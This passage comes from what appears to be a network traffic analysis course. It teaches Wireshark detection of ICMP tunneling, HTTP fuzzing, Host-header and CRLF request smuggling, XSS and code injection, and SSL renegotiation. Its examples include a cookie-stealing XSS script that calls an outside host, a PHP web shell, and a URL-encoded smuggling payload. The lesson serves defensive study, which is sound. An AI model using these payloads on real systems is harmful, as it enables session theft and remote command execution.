+<p>Suppose we noticed fragmentation occurring within our ICMP traffic as it is above, this would indicate a large amount of data being transferred via ICMP. In order to understand this behavior, we should look at a normal ICMP request. We may note that the data is something reasonable like 48 bytes.</p>
+<p><img class="md-image" src="../../assets/media/79/794112ec0b8e1b79.webp" alt="ICMP echo request packet details: Type 8, checksum correct, sequence number 256, timestamp July 17, 2023, data length 48 bytes." width="658" height="262" loading="lazy" decoding="async" data-full="../../assets/media/79/794112ec0b8e1b79.webp" data-caption="ICMP echo request packet details: Type 8, checksum correct, sequence number 256, timestamp July 17, 2023, data length 48 bytes."></p>
+<p>However a suspicious ICMP request might have a large data length like 38000 bytes.</p>
+<p><img class="md-image" src="../../assets/media/14/14bc8be513879682.webp" alt="ICMP echo request packet details: Type 8, checksum correct, sequence number 0, data length 38000 bytes." width="650" height="234" loading="lazy" decoding="async" data-full="../../assets/media/14/14bc8be513879682.webp" data-caption="ICMP echo request packet details: Type 8, checksum correct, sequence number 0, data length 38000 bytes."></p>
+<p>If we would like to take a look at the data in transit, we can look on the right side of our screen in Wireshark. In this case, we might notice something like a Username and Password being pinged to an external or internal host. This is a direct indication of ICMP tunneling.</p>
+<p><img class="md-image" src="../../assets/media/7d/7da4fcc5cbd30b9a.webp" alt="Hex dump showing repeated patterns of &quot;Username: root; Password: rd123$&quot;." width="534" height="557" loading="lazy" decoding="async" data-full="../../assets/media/7d/7da4fcc5cbd30b9a.webp" data-caption="Hex dump showing repeated patterns of &quot;Username: root; Password: rd123$&quot;."></p>
+<p>On the other hand, more advanced adversaries will utilize encoding or encryption when transmitting exfiltrated data, even in the case of ICMP tunneling. Suppose we noticed the following.</p>
+<p><img class="md-image" src="../../assets/media/dc/dc3680d1729589cf.webp" alt="Hex dump with repeated patterns of encoded text." width="553" height="561" loading="lazy" decoding="async" data-full="../../assets/media/dc/dc3680d1729589cf.webp" data-caption="Hex dump with repeated patterns of encoded text."></p>
+<p>We could copy this value out of Wireshark and decode it within linux with the base64 utility.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">echo 'VGhpcyBpcyBhIHNlY3VyZSBrZXk6IEtleTEyMzQ1Njc4OQo=' | base64 -d
+</code></pre></div><p>This would also be a case where ICMP tunneling is observed. In many cases, if the ICMP data length is larger than 48-bytes, we know something fishy is going on, and should always look into it.</p>
+<h2 id="section-11-h2-4" class="anchored">Preventing ICMP Tunneling</h2>
+<p>In order to prevent ICMP tunneling from occurring we can conduct the following actions.</p>
+<ol>
+<li>
+<p><code>Block ICMP Requests</code> - Simply, if ICMP is not allowed, attackers will not be able to utilize it.</p>
+</li>
+<li>
+<p><code>Inspect ICMP Requests and Replies for Data</code> - Stripping data, or inspecting data for malicious content on these requests and replies can allow us better insight into our environment, and the ability to prevent this data exfiltration.</p>
+</li>
+</ol>
+</div></section>
+<section class="lesson" id="section-12" data-section="12"><div class="lesson-kicker">Bagian 12</div><h1>HTTP/HTTPs Service Enumeration<a class="anchor" href="#section-12" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p><strong>Related PCAP File(s)</strong>:</p>
+<ul>
+<li><code>basic_fuzzing.pcapng</code></li>
+</ul>
+<hr>
+<p>Many times, we might notice strange traffic to our web servers. In one of these cases, we might see that one host is generating excessive traffic with HTTP or HTTPs. Attackers like to abuse the transport layer many times, as the applications running on our servers might be vulnerable to different attacks. As such, we need to understand how to recognize the steps an attacker will take to gather information, exploit, and abuse our web servers.</p>
+<p>Generally speaking, we can detect and identify fuzzing attempts through the following</p>
+<ol>
+<li><code>Excessive HTTP/HTTPs traffic from one host</code></li>
+<li><code>Referencing our web server's access logs for the same behavior</code></li>
+</ol>
+<p>Primarily, attackers will attempt to fuzz our server to gather information before attempting to launch an attack. We might already have a <code>Web Application Firewall</code> in place to prevent this, however, in some cases we might not, especially if this server is internal.</p>
+<h2 id="section-12-h2-1" class="anchored">Finding Directory Fuzzing</h2>
+<p>Directory fuzzing is used by attackers to find all possible web pages and locations in our web applications. We can find this during our traffic analysis by limiting our Wireshark view to only http traffic.</p>
+<ul>
+<li><code>http</code></li>
+</ul>
+<p><img class="md-image" src="../../assets/media/26/2653999002d37829.webp" alt="Wireshark capture showing HTTP requests from 192.168.10.5 to 192.168.10.1, including unauthorized access attempts to various files." width="895" height="415" loading="lazy" decoding="async" data-full="../../assets/media/26/2653999002d37829.webp" data-caption="Wireshark capture showing HTTP requests from 192.168.10.5 to 192.168.10.1, including unauthorized access attempts to various files."></p>
+<p>Secondarily, if we wanted to remove the responses from our server, we could simply specify <code>http.request</code></p>
+<p><img class="md-image" src="../../assets/media/83/834df94fb05b995f.webp" alt="Wireshark capture showing HTTP requests from 192.168.10.5 to 192.168.10.1, including attempts to access various files." width="837" height="363" loading="lazy" decoding="async" data-full="../../assets/media/83/834df94fb05b995f.webp" data-caption="Wireshark capture showing HTTP requests from 192.168.10.5 to 192.168.10.1, including attempts to access various files."></p>
+<p>Directory fuzzing is quite simple to detect, as it will in most cases show the following signs</p>
+<ol>
+<li>
+<p><code>A host will repeatedly attempt to access files on our web server which do not exist (response 404)</code>.</p>
+</li>
+<li>
+<p><code>A host will send these in rapid succession</code>.</p>
+</li>
+</ol>
+<p>We can also always reference this traffic within our access logs on our web server. For Apache this would look like the following two examples. To use grep, we could filter like so:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">cat access.log | grep "192.168.10.5"
+
+192.168.10.5 - - [18/Jul/2023:12:58:07 -0600] "GET /randomfile1 HTTP/1.1" 404 435 "-" "Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1)"
+192.168.10.5 - - [18/Jul/2023:12:58:07 -0600] "GET /frand2 HTTP/1.1" 404 435 "-" "Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1)"
+192.168.10.5 - - [18/Jul/2023:12:58:07 -0600] "GET /.bash_history HTTP/1.1" 404 435 "-" "Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1)"
+192.168.10.5 - - [18/Jul/2023:12:58:07 -0600] "GET /.bashrc HTTP/1.1" 404 435 "-" "Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1)"
+192.168.10.5 - - [18/Jul/2023:12:58:07 -0600] "GET /.cache HTTP/1.1" 404 435 "-" "Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1)"
+192.168.10.5 - - [18/Jul/2023:12:58:07 -0600] "GET /.config HTTP/1.1" 404 435 "-" "Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1)"
+192.168.10.5 - - [18/Jul/2023:12:58:07 -0600] "GET /.cvs HTTP/1.1" 404 435 "-" "Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1)"
+192.168.10.5 - - [18/Jul/2023:12:58:07 -0600] "GET /.cvsignore HTTP/1.1" 404 435 "-" "Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1)"
+192.168.10.5 - - [18/Jul/2023:12:58:07 -0600] "GET /.forward HTTP/1.1" 404 435 "-" "Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1)"
+...SNIP...
+</code></pre></div><p>And to use awk, we could do the following</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">cat access.log | awk '$1 == "192.168.10.5"'
+
+192.168.10.5 - - [18/Jul/2023:12:58:07 -0600] "GET /randomfile1 HTTP/1.1" 404 435 "-" "Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1)"
+192.168.10.5 - - [18/Jul/2023:12:58:07 -0600] "GET /frand2 HTTP/1.1" 404 435 "-" "Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1)"
+192.168.10.5 - - [18/Jul/2023:12:58:07 -0600] "GET /.bash_history HTTP/1.1" 404 435 "-" "Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1)"
+192.168.10.5 - - [18/Jul/2023:12:58:07 -0600] "GET /.bashrc HTTP/1.1" 404 435 "-" "Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1)"
+192.168.10.5 - - [18/Jul/2023:12:58:07 -0600] "GET /.cache HTTP/1.1" 404 435 "-" "Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1)"
+192.168.10.5 - - [18/Jul/2023:12:58:07 -0600] "GET /.config HTTP/1.1" 404 435 "-" "Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1)"
+192.168.10.5 - - [18/Jul/2023:12:58:07 -0600] "GET /.cvs HTTP/1.1" 404 435 "-" "Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1)"
+192.168.10.5 - - [18/Jul/2023:12:58:07 -0600] "GET /.cvsignore HTTP/1.1" 404 435 "-" "Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1)"
+192.168.10.5 - - [18/Jul/2023:12:58:07 -0600] "GET /.forward HTTP/1.1" 404 435 "-" "Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1)"
+192.168.10.5 - - [18/Jul/2023:12:58:07 -0600] "GET /.git/HEAD HTTP/1.1" 404 435 "-" "Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1)"
+192.168.10.5 - - [18/Jul/2023:12:58:07 -0600] "GET /.history HTTP/1.1" 404 435 "-" "Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1)"
+192.168.10.5 - - [18/Jul/2023:12:58:07 -0600] "GET /.hta HTTP/1.1" 403 438 "-" "Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1)"
+...SNIP...
+</code></pre></div><h2 id="section-12-h2-2" class="anchored">Finding Other Fuzzing Techniques</h2>
+<p>However, there are other types of fuzzing which attackers might employ against our web servers. Some of these could include fuzzing dynamic or static elements of our web pages such as id fields. Or in some other cases, the attacker might look for IDOR vulnerabilities in our site, especially if we are handling json parsing (changing <code>return=max</code> to <code>return=min</code>).</p>
+<p>To limit traffic to just one host we can employ the following filter:</p>
+<ul>
+<li><code>http.request and ((ip.src_host == &lt;suspected IP&gt;) or (ip.dst_host == &lt;suspected IP&gt;))</code></li>
+</ul>
+<p><img class="md-image" src="../../assets/media/f2/f261efc7ee369b6f.webp" alt="Wireshark capture showing HTTP requests from 192.168.10.5 to 192.168.10.7, accessing user IDs." width="872" height="411" loading="lazy" decoding="async" data-full="../../assets/media/f2/f261efc7ee369b6f.webp" data-caption="Wireshark capture showing HTTP requests from 192.168.10.5 to 192.168.10.7, accessing user IDs."></p>
+<p>Secondarily, we can always build an overall picture by right clicking any of these requests, going to follow, and follow HTTP stream.</p>
+<p><img class="md-image" src="../../assets/media/03/03bc3531bd375c40.webp" alt="HTTP 404 error page showing 'Not Found' for user IDs 8 and 9 on server 192.168.10.7." width="586" height="635" loading="lazy" decoding="async" data-full="../../assets/media/03/03bc3531bd375c40.webp" data-caption="HTTP 404 error page showing 'Not Found' for user IDs 8 and 9 on server 192.168.10.7."></p>
+<p>Suppose we notice that a lot of requests were sent in rapid succession, this would indicate a fuzzing attempt, and we should carry out additional investigative efforts against the host in question.</p>
+<p>However sometimes attackers will do the following to prevent detection</p>
+<ol>
+<li>
+<p><code>Stagger these responses across a longer period of time.</code></p>
+</li>
+<li>
+<p><code>Send these responses from multiple hosts or source addresses.</code></p>
+</li>
+</ol>
+<h2 id="section-12-h2-3" class="anchored">Preventing Fuzzing Attempts</h2>
+<p>We can aim to prevent fuzzing attempts from adversaries by conducting the following actions.</p>
+<ol>
+<li>
+<p><code>Maintain our virtualhost or web access configurations to return the proper response codes to throw off these scanners.</code></p>
+</li>
+<li>
+<p><code>Establish rules to prohibit these IP addresses from accessing our server through our web application firewall.</code></p>
+</li>
+</ol>
+</div></section>
+<section class="lesson" id="section-13" data-section="13"><div class="lesson-kicker">Bagian 13</div><h1>Strange HTTP Headers<a class="anchor" href="#section-13" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p><strong>Related PCAP File(s)</strong>:</p>
+<ul>
+<li><code>CRLF_and_host_header_manipulation.pcapng</code></li>
+</ul>
+<hr>
+<p>We might not notice anything like fuzzing right away when analyzing our web server's traffic. However, this does not always indicate that nothing bad is happening. Instead, we can always look a little bit deeper. In order to do so, we might look for strange behavior among HTTP requests. Some of which are weird headers like</p>
+<ol>
+<li><code>Weird Hosts (Host: )</code></li>
+<li><code>Unusual HTTP Verbs</code></li>
+<li><code>Changed User Agents</code></li>
+</ol>
+<h2 id="section-13-h2-1" class="anchored">Finding Strange Host Headers</h2>
+<p>In order to start, as we would normally do, we can limit our view in Wireshark to only http replies and requests.</p>
+<ul>
+<li><code>http</code></li>
+</ul>
+<p><img class="md-image" src="../../assets/media/7d/7d8b683361b9d094.webp" alt="Wireshark capture showing HTTP requests between 192.168.10.5 and 192.168.10.7, including file and login page accesses." width="979" height="409" loading="lazy" decoding="async" data-full="../../assets/media/7d/7d8b683361b9d094.webp" data-caption="Wireshark capture showing HTTP requests between 192.168.10.5 and 192.168.10.7, including file and login page accesses."></p>
+<p>Then, we can find any irregular Host headers with the following command. We specify our web server's real IP address to exclude any entries which use this real header. If we were to do this for an external web server, we could specify the domain name here.</p>
+<ul>
+<li><code>http.request and (!(http.host == "192.168.10.7"))</code></li>
+</ul>
+<p><img class="md-image" src="../../assets/media/20/20ba4b6cf0960941.webp" alt="Wireshark capture showing repeated HTTP requests from 192.168.10.5 to 192.168.10.7 for login.php with file parameter." width="940" height="342" loading="lazy" decoding="async" data-full="../../assets/media/20/20ba4b6cf0960941.webp" data-caption="Wireshark capture showing repeated HTTP requests from 192.168.10.5 to 192.168.10.7 for login.php with file parameter."></p>
+<p>Suppose we noticed that this filter returned some results, we could dig into these HTTP requests a little deeper to find out what hosts these bad actors might have tried to use. We might commonly notice <code>127.0.0.1</code>.</p>
+<p><img class="md-image" src="../../assets/media/f2/f20a97514d4fd942.webp" alt="HTTP GET request for login.php with file parameter, showing headers and response details." width="1045" height="313" loading="lazy" decoding="async" data-full="../../assets/media/f2/f20a97514d4fd942.webp" data-caption="HTTP GET request for login.php with file parameter, showing headers and response details."></p>
+<p>Or instead something like admin.</p>
+<p><img class="md-image" src="../../assets/media/9e/9edf6dcc67527577.webp" alt="HTTP GET request for login.php with file parameter, showing headers and response details." width="1047" height="315" loading="lazy" decoding="async" data-full="../../assets/media/9e/9edf6dcc67527577.webp" data-caption="HTTP GET request for login.php with file parameter, showing headers and response details."></p>
+<p>Attackers will attempt to use different host headers to gain levels of access they would not normally achieve through the legitimate host. They may use proxy tools like burp suite or others to modify these before sending them to the server. In order to prevent successful exploitation beyond only detecting these events, we should always do the following.</p>
+<ol>
+<li><code>Ensure that our virtualhosts or access configurations are setup correctly to prevent this form of access.</code></li>
+<li><code>Ensure that our web server is up to date.</code></li>
+</ol>
+<h2 id="section-13-h2-2" class="anchored">Analyzing Code 400s and Request Smuggling</h2>
+<p>We might also notice some bad responses from our web server, like code 400s. These codes indicate a bad request from the client, so they can be a good place to start when detecting malicious actions via http/https. In order to filter for these, we can use the following</p>
+<ul>
+<li><code>http.response.code == 400</code></li>
+</ul>
+<p><img class="md-image" src="../../assets/media/00/00d84df5d352216d.webp" alt="Wireshark capture showing HTTP 400 Bad Request responses between 192.168.10.7 and 192.168.10.5." width="896" height="162" loading="lazy" decoding="async" data-full="../../assets/media/00/00d84df5d352216d.webp" data-caption="Wireshark capture showing HTTP 400 Bad Request responses between 192.168.10.7 and 192.168.10.5."></p>
+<p>Suppose we were to follow one of these HTTP streams, we might notice the following from the client.</p>
+<p><img class="md-image" src="../../assets/media/38/38df8406f6dc8862.webp" alt="HTTP GET request for login.php with encoded parameters, showing headers." width="1249" height="111" loading="lazy" decoding="async" data-full="../../assets/media/38/38df8406f6dc8862.webp" data-caption="HTTP GET request for login.php with encoded parameters, showing headers."></p>
+<p>This is commonly referred to as HTTP request smuggling or CRLF (Carriage Return Line Feed). Essentially, an attacker will try the following.</p>
+<ul>
+<li><code>GET%20%2flogin.php%3fid%3d1%20HTTP%2f1.1%0d%0aHost%3a%20192.168.10.5%0d%0a%0d%0aGET%20%2fuploads%2fcmd2.php%20HTTP%2f1.1%0d%0aHost%3a%20127.0.0.1%3a8080%0d%0a%0d%0a%20HTTP%2f1.1 Host: 192.168.10.5</code></li>
+</ul>
+<p>Which will be decoded by our server like this.</p>
+<div class="code-block"><div class="code-head"><span>text</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-text">GET /login.<span class="hljs-property">php</span>?<span class="hljs-variable language_">id</span>=<span class="hljs-number">1</span> HTTP/<span class="hljs-number">1.1</span>
+Host: <span class="hljs-number">192.168</span>.<span class="hljs-number">10.5</span>
+
+GET /uploads/cmd2.<span class="hljs-property">php</span> HTTP/<span class="hljs-number">1.1</span>
+<span class="hljs-variable">Host</span>: <span class="hljs-number">127.0</span>.<span class="hljs-number">0.1</span>:<span class="hljs-number">8080</span>
+
+ HTTP/<span class="hljs-number">1.1</span>
+<span class="hljs-variable">Host</span>: <span class="hljs-number">192.168</span>.<span class="hljs-number">10.5</span>
+</code></pre></div><p>Essentially, in cases where our configurations are vulnerable, the first request will go through, and the second request will as well shortly after. This can give an attacker levels of access that we would normally prohibit. This occurs due to our configuration looking like the following.</p>
+<h2 id="section-13-h2-3" class="anchored">Apache Configuration</h2>
+<div class="code-block"><div class="code-head"><span>txt</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-txt">&lt;VirtualHost *:80&gt;
+
+    RewriteEngine on
+    RewriteRule "^/categories/(.*)" "http://192.168.10.100:8080/categories.php?id=$1" [P]
+    ProxyPassReverse "/categories/" "http://192.168.10.100:8080/"
+
+&lt;/VirtualHost&gt;
+</code></pre></div><p><a href="https://github.com/dhmosfunk/CVE-2023-25690-POC" target="_blank" rel="noopener noreferrer">CVE-2023-25690</a></p>
+<p>As such watching for these code 400s can give clear indication to adversarial actions during our traffic analysis efforts. Additionally, we would notice if an attacker is successful with this attack by finding the code <code>200</code> (<code>success</code>) in response to one of the requests which look like this.</p>
+</div></section>
+<section class="lesson" id="section-14" data-section="14"><div class="lesson-kicker">Bagian 14</div><h1>Cross-Site Scripting (XSS) &amp; Code Injection Detection<a class="anchor" href="#section-14" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p><strong>Related PCAP File(s)</strong>:</p>
+<ul>
+<li><code>XSS_Simple.pcapng</code></li>
+</ul>
+<hr>
+<p>Suppose we were looking through our HTTP requests and noticed that a good amount of requests were being sent to an internal "server," we did not recognize. This could be a clear indication of cross-site scripting. Let's take the following output for example.</p>
+<p><img class="md-image" src="../../assets/media/4b/4b1a61e1b093363e.webp" alt="Wireshark capture showing HTTP requests with cookies between 192.168.10.3 and 192.168.10.5." width="1028" height="463" loading="lazy" decoding="async" data-full="../../assets/media/4b/4b1a61e1b093363e.webp" data-caption="Wireshark capture showing HTTP requests with cookies between 192.168.10.3 and 192.168.10.5."></p>
+<p>We might notice alot of values being sent over, and in real cases this might not be as obvious that these are user's cookies/tokens. Instead, it might even be encoded or encrypted while it is in transit. Essentially speaking, cross-site scripting works through an attacker injecting malicious javascript or script code into one of our web pages through user input. When other users visit our web server their browsers will execute this code. Attackers in many cases will utilize this technique to steal tokens, cookies, session values, and more. If we were to follow one of these requests it would look like the following.</p>
+<p><img class="md-image" src="../../assets/media/52/527522887b020b6c.webp" alt="HTTP GET request with cookie parameter, resulting in 404 error response." width="891" height="401" loading="lazy" decoding="async" data-full="../../assets/media/52/527522887b020b6c.webp" data-caption="HTTP GET request with cookie parameter, resulting in 404 error response."></p>
+<p>Getting down to the root of where this code is originating can be somewhat tricky. However, suppose we had a user comment area on our web server. We might notice one of the comments looks like the following.</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript">&lt;script&gt;
+  <span class="hljs-variable language_">window</span>.<span class="hljs-title function_">addEventListener</span>(<span class="hljs-string">"load"</span>, <span class="hljs-keyword">function</span>(<span class="hljs-params"></span>) {
+    <span class="hljs-keyword">const</span> url = <span class="hljs-string">"http://192.168.0.19:5555"</span>;
+    <span class="hljs-keyword">const</span> params = <span class="hljs-string">"cookie="</span> + <span class="hljs-built_in">encodeURIComponent</span>(<span class="hljs-variable language_">document</span>.<span class="hljs-property">cookie</span>);
+    <span class="hljs-keyword">const</span> request = <span class="hljs-keyword">new</span> <span class="hljs-title class_">XMLHttpRequest</span>();
+    request.<span class="hljs-title function_">open</span>(<span class="hljs-string">"GET"</span>, url + <span class="hljs-string">"?"</span> + params);
+    request.<span class="hljs-title function_">send</span>();
+  });
+&lt;/script&gt;
+</code></pre></div><p>This would be successful cross-site scripting from the attacker, and as such we would want to remove this comment quickly, and even in most cases bring our server down to fix the issue before it persists. We might also notice in some cases, that an attacker might attempt to inject code into these fields like the following two examples.</p>
+<p>In order for them to get command and control through PHP.</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php"><span class="hljs-meta">&lt;?php</span> <span class="hljs-title function_ invoke__">system</span>(<span class="hljs-variable">$_GET</span>[<span class="hljs-string">'cmd'</span>]); <span class="hljs-meta">?&gt;</span>
+</code></pre></div><p>Or to execute a single command with PHP:</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php"><span class="hljs-meta">&lt;?php</span> <span class="hljs-keyword">echo</span> `whoami` <span class="hljs-meta">?&gt;</span>
+</code></pre></div><h4>Preventing XSS and Code Injection</h4>
+<p>In order to prevent these threats after we detect them, we can do the following.</p>
+<ol>
+<li>
+<p><code>Sanitize and handle user input in an acceptable manner.</code></p>
+</li>
+<li>
+<p><code>Do not interpret user input as code.</code></p>
+</li>
+</ol>
+</div></section>
+<section class="lesson" id="section-15" data-section="15"><div class="lesson-kicker">Bagian 15</div><h1>SSL Renegotiation Attacks<a class="anchor" href="#section-15" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p><strong>Related PCAP File(s)</strong>:</p>
+<ul>
+<li><code>SSL_renegotiation_edited.pcapng</code></li>
+</ul>
+<hr>
+<p>Although HTTP traffic is unencrypted, we sometimes will run into encrypted HTTPs traffic. As such, knowing the indicators and signs of malicious HTTPs traffic is crucial to our traffic analysis efforts.</p>
+<h2 id="section-15-h2-1" class="anchored">HTTPs Breakdown</h2>
+<p>Unlike HTTP, which is a stateless protocol, HTTPs incorporates encryption to provide security for web servers and clients. It does so with the following.</p>
+<ol>
+<li><code>Transport Layer Security (Transport Layer Security)</code></li>
+<li><code>Secure Sockets Layer (SSL)</code></li>
+</ol>
+<p>Generally speaking, when a client establishes a HTTPs connection with a server, it conducts the following.</p>
+<ol>
+<li>
+<p><code>Handshake:</code> The server and client undergo a handshake when establishing an HTTPs connection. During this handshake, the client and server agree upon which encryption algorithms to use, and exchange their certificates.</p>
+</li>
+<li>
+<p><code>Encryption</code>: Upon completion of the handshake, the client and the server use the prior agreed upon encryption algorithm to encrypt further data communicated between them.</p>
+</li>
+<li>
+<p><code>Further Data Exchange:</code> Once the encrypted connection is established, the client and the server will continue to exchange data between each other. This data could be web pages, images, or other web resources.</p>
+</li>
+<li>
+<p><code>Decryption:</code> When the client transmits to the server, or the server transmits to the client, they must decrypt this data with the private and public keys.</p>
+</li>
+</ol>
+<p>As such, one of the more common HTTPs based attacks are SSL renegotiation, in which an attacker will negotiate the session to the lowest possible encryption standard.</p>
+<p>However there are other encryption attacks we should be aware of like the <code>heartbleed vulnerability</code></p>
+<p><a href="https://heartbleed.com/" target="_blank" rel="noopener noreferrer">The Heartbleed Vulnerability CVE-2014-0160</a></p>
+<hr>
+<h2 id="section-15-h2-2" class="anchored">TLS and SSL Handshakes</h2>
+<p>In order to establish an encrypted connection, the client and server must undergo the handshake process. Fortunately for us, TLS and SSL handshakes are mostly similar in their steps.</p>
+<p><img class="md-image" src="../../assets/media/08/08ebc865312bd5db.webp" alt="Diagram of a TCP and TLS handshake between client and server, showing SYN, SYN ACK, ACK, ClientHello, ServerHello, Certificate, and key exchange steps." width="1600" height="914" loading="lazy" decoding="async" data-full="../../assets/media/08/08ebc865312bd5db.webp" data-caption="Diagram of a TCP and TLS handshake between client and server, showing SYN, SYN ACK, ACK, ClientHello, ServerHello, Certificate, and key exchange steps."></p>
+<p>To break it down further, we might observe the following occur during our traffic analysis efforts.</p>
+<ol>
+<li>
+<p><code>Client Hello</code> - The initial step is for the client to send its hello message to the server. This message contains information like what TLS/SSL versions are supported by the client, a list of cipher suites (aka encryption algorithms), and random data (nonces) to be used in the following steps.</p>
+</li>
+<li>
+<p><code>Server Hello</code> - Responding to the client Hello, the server will send a Server Hello message. This message includes the server's chosen TLS/SSL version, its selected cipher suite from the client's choices, and an additional nonce.</p>
+</li>
+<li>
+<p><code>Certificate Exchange</code> - The server then sends its digital certificate to the client, proving its identity. This certificate includes the server's public key, which the client will use to conduct the key exchange process.</p>
+</li>
+<li>
+<p><code>Key Exchange</code> - The client then generates what is referred to as the premaster secret. It then encrypts this secret using the server's public key from the certificate and sends it on to the server.</p>
+</li>
+<li>
+<p><code>Session Key Derivation</code> - Then both the client and the server use the nonces exchanged in the first two steps, along with the premaster secret to compute the session keys. These session keys are used for symmetric encryption and decryption of data during the secure connection.</p>
+</li>
+<li>
+<p><code>Finished Messages</code> - In order to verify the handshake is completed and successful, and also that both parties have derived the same session keys, the client and server exchange finished messages. This message contains the hash of all previous handshake messages and is encrypted using the session keys.</p>
+</li>
+<li>
+<p><code>Secure Data Exchange</code> - Now that the handshake is complete, the client and the server can now exchange data over the encrypted channel.</p>
+</li>
+</ol>
+<p>We can also look at this from a general algorithmic perspective.</p>
+<div class="table-wrap"><table><thead>
+<tr>
+<th><strong>Handshake Step</strong></th>
+<th><strong>Relevant Calculations</strong></th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>Client Hello</code></td>
+<td><code>ClientHello = { ClientVersion, ClientRandom, Ciphersuites, CompressionMethods }</code></td>
+</tr>
+<tr>
+<td><code>Server Hello</code></td>
+<td><code>ServerHello = { ServerVersion, ServerRandom, Ciphersuite, CompressionMethod</code> }</td>
+</tr>
+<tr>
+<td><code>Certificate Exchange</code></td>
+<td><code>ServerCertificate = { ServerPublicCertificate }</code></td>
+</tr>
+<tr>
+<td><code>Key Exchange</code></td>
+<td><ul><li><code>ClientDHPrivateKey</code></li><li><code>ClientDHPublicKey = DH_KeyGeneration(ClientDHPrivateKey)</code></li><li><code>ClientKeyExchange = { ClientDHPublicKey }</code></li><li><code>ServerDHPrivateKey</code></li><li><code>ServerDHPublicKey = DH_KeyGeneration(ServerDHPrivateKey)</code></li><li><code>ServerKeyExchange = { ServerDHPublicKey }</code></li></ul></td>
+</tr>
+<tr>
+<td><code>Premaster Secret</code></td>
+<td><ul><li><code>PremasterSecret = DH_KeyAgreement(ServerDHPublicKey, ClientDHPrivateKey)</code></li><li><code>PremasterSecret = DH_KeyAgreement(ClientDHPublicKey, ServerDHPrivateKey)</code></li></ul></td>
+</tr>
+<tr>
+<td><code>Session Key Derivation</code></td>
+<td><code>MasterSecret = PRF(PremasterSecret, "master secret", ClientNonce + ServerNonce</code>)</td>
+</tr>
+<tr>
+<td></td>
+<td><code>KeyBlock = PRF(MasterSecret, "key expansion", ServerNonce + ClientNonce)</code></td>
+</tr>
+<tr>
+<td><code>Extraction of Session Keys</code></td>
+<td><ul><li><code>ClientWriteMACKey = First N bytes of KeyBlock</code></li><li><code>ServerWriteMACKey = Next N bytes of KeyBlock</code></li><li><code>ClientWriteKey = Next N bytes of KeyBlock</code></li><li><code>ServerWriteKey = Next N bytes of KeyBlock</code></li><li><code>ClientWriteIV = Next N bytes of KeyBlock</code></li><li><code>ServerWriteIV = Next N bytes of KeyBlock</code></li></ul></td>
+</tr>
+<tr>
+<td><code>Finished Messages</code></td>
+<td><code>FinishedMessage = PRF(MasterSecret, "finished", Hash(ClientHello + ServerHello))</code></td>
+</tr>
+</tbody>
+</table></div><h2 id="section-15-h2-3" class="anchored">Diving into SSL Renegotiation Attacks</h2>
+<p>In order to find irregularities in handshakes, we can utilize TCP dump and Wireshark as we have done before. In order to filter to only handshake messages we can use this filter in Wireshark.</p>
+<ul>
+<li><code>ssl.record.content_type == 22</code></li>
+</ul>
+<p>The content type 22 specifies handshake messages only. Specifying this filter we should get a view like the following.</p>
+<p><img class="md-image" src="../../assets/media/8a/8a69b2471891add0.webp" alt="Wireshark capture showing TLS handshake with Client Hello and key exchange between 192.168.10.56 and 192.168.10.23." width="1102" height="156" loading="lazy" decoding="async" data-full="../../assets/media/8a/8a69b2471891add0.webp" data-caption="Wireshark capture showing TLS handshake with Client Hello and key exchange between 192.168.10.56 and 192.168.10.23."></p>
+<p>When we are looking for SSL renegotiation attacks, we can look for the following.</p>
+<ol>
+<li>
+<p><code>Multiple Client Hellos</code> - This is the most obvious sign of an SSL renegotiation attack. We will notice multiple client hellos from one client within a short period like above. The attacker repeats this message to trigger renegotiation and hopefully get a lower cipher suite.</p>
+</li>
+<li>
+<p><code>Out of Order Handshake Messages</code> - Simply put, sometimes we will see some out of order traffic due to packet loss and others, but in the case of SSL renegotiation some obvious signs would be the server receiving a client hello after completion of the handshake.</p>
+</li>
+</ol>
+<p>An attacker might conduct this attack against us for the following reasons</p>
+<ol>
+<li>
